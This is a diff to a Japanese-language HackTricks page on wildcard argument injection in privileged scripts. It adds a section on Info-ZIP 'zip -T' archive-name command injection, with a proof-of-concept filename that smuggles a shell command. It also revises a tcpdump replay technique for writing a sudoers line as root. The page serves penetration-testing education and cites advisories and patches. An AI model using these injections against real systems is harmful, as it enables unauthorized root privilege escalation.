@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> ワイルドカード（別名 *glob*）による**引数インジェクション**は、特権スクリプトが、引用符で囲まれていない `*` のようなワイルドカードを使って、`tar`、`chown`、`rsync`、`zip`、`7z` などの Unix バイナリを実行すると発生します。  
-> シェルはバイナリを実行する**前に**ワイルドカードを展開するため、作業ディレクトリ内にファイルを作成できる攻撃者は、`-`で始まるファイル名を作り、それらを**データではなくオプション**として解釈させることができ、任意のフラグ、さらにはコマンドまで紛れ込ませることができます。<sup>[[6]](#references)</sup>
-> このページでは、2023～2025年における、特に有用なプリミティブ、最新の研究、最新の検出手法をまとめています。
+> ワイルドカード（別名*glob*）**引数インジェクション**は、特権スクリプトが、引用符で囲まれていない`tar`、`chown`、`rsync`、`zip`、`7z`などのUnixバイナリを、`*`のようなワイルドカード付きで実行すると発生します。  
+> シェルはバイナリを実行する**前に**ワイルドカードを展開するため、作業ディレクトリ内にファイルを作成できる攻撃者は、`-`で始まるファイル名を細工し、それらが**データではなくオプションとして**解釈されるようにできます。これにより、任意のフラグやコマンドさえも事実上紛れ込ませることができます。<sup>[[6]](#references)</sup>
+> このページでは、2026年までの有用なプリミティブと最新の研究を紹介します。
+
+特権ジョブの調査については、[cronとsystemdタイマー](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md)を参照してください。デーモン固有のrsyncの露出については、[rsyncのペネトレーションテスト](../../network-services-pentesting/873-pentesting-rsync.md)を参照してください。
 
 ## <span class="translation-source-anchor" id="chown--chmod"></span>所有者変更 / 権限変更
 
@@ -107,7 +109,24 @@ root が次のようなコマンドを実行するとします：
 
 ## zip
 
-アプリケーションがユーザー制御のファイル名を `zip` に渡す場合（ワイルドカードを介する場合、または `--` を付けずに名前を列挙する場合）、非常に実用的な手法が 2 つあります。<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Info-ZIP `zip -T` におけるアーカイブ名のインジェクション
+
+特権ラッパーが攻撃者の指定した名前のアーカイブを `zip -T` で**テストする**場合にも、別の攻撃経路が存在します。ラッパーがその名前を引用符で囲んだ1つの引数として渡し、`*` を展開しない場合でも同様です。影響を受けるUnix版Info-ZIPのビルドでは、テスターの起動に使うコマンドにアーカイブのパス名が展開されます。その結果、アーカイブのエントリでも、注入された `-TT` オプションでもなく、アーカイブの**ファイル名**に含まれるシェルのメタ文字によって、ラッパーの権限でコードが実行される可能性があります。<sup>[[19]](#references)[[20]](#references)</sup>
+
+インストール済みパッケージに修正が適用されているか確認してください。Debianでは `zip` 3.0-16で修正されており、ベンダーによるバックポートでは異なるバージョン番号が使われていることがあります。元の報告では、macOSの `zip` ビルドは影響を受けていませんでした。<sup>[[19]](#references)[[21]](#references)</sup>
+
+影響を受けるビルドを使い、使い捨てのテストディレクトリでこの無害な検証を行うと、シェル構文を含むリテラルなファイル名のアーカイブが作成され、その後 `zip -T` でテストされます。マーカーファイルは、テスターのコマンドがシェルによって解釈されたことを示します。有効なアーカイブを作成する以上に、アーカイブの内容を**制御する必要はありません**。<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>オプションのように見えるメンバーのファイル名
+
+アプリケーションがユーザー制御のファイル名を（ワイルドカード経由、または`--`なしで名前を列挙して）`zip`に渡す場合に使える、実用的な基本手法がほかに2つあります。これらは、アーカイブのパス名ではなく、*メンバー*として渡される引数を制御する必要があります。<sup>[[2]](#references)[[3]](#references)</sup>
 
 - テスト用フックを使った RCE：`-T` は「アーカイブをテスト」する機能を有効にし、`-TT <cmd>`でテスターを任意のプログラムに置き換えます（長い形式：`--unzip-command <cmd>`）。`-` で始まるファイル名を注入できる場合は、短いオプションの解析が機能するよう、フラグを別々のファイル名に分けてください。<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- 細工したPCAPを`-r`で再生して、任意の内容を書き込みます（たとえば、sudoersの行を追加する）。<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r` 経由で細工したキャプチャをリプレイし、PCAP形式で書き込みます。`-w` の出力にはバイナリのPCAPヘッダーが含まれるため、一般的な任意バイト列の完全な書き込みには**なりません**。sudoers などのテキストコンシューマーは、ヘッダーを無効な構文として拒否しても、その後のペイロード行を受け入れる場合があります。この書き込みに依存する前に、コンシューマーの動作を確認してください。<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>正確なASCIIペイロードを含むPCAPを作成し、root権限で書き込む</summary>
+<summary>sudoers 行を埋め込んだ PCAP をリプレイする</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp`のマニュアル](https://man.openbsd.org/scp)
 - [18] [tcpdump(8)のマニュアル](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP のテストオプションによるコマンドインジェクション](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP のテストオプションによるコマンドインジェクションの開示](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIPコマンドインジェクションの修正](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
